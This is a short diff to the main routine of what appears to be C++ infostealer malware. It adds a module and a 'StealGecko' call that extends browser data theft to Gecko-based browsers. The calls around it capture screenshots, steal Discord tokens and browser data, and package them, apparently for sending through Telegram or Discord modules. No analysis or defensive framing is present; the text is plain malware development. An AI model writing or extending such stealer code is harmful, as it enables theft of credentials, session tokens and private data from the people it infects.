@@ -12,6 +12,7 @@
 #include "modules/package.h"
 #include "modules/dtoken.h"
 #include "modules/browser.h"
+#include "modules/gecko.h"
 #include "modules/telegram.h"
 #include "modules/discord.h"
 
@@ -30,6 +31,7 @@ int main() {
     std::vector<Shot> shots = CaptureScreens();
     std::vector<DiscordHit> hits = StealDiscordTokens();
     BrowserOut brow = StealBrowsers();
+    StealGecko(brow);
 
     std::string spark = BuildSpark(sys, geo);
     Package pkg = BuildPackage(sys, spark, clip, shots, hits, brow);
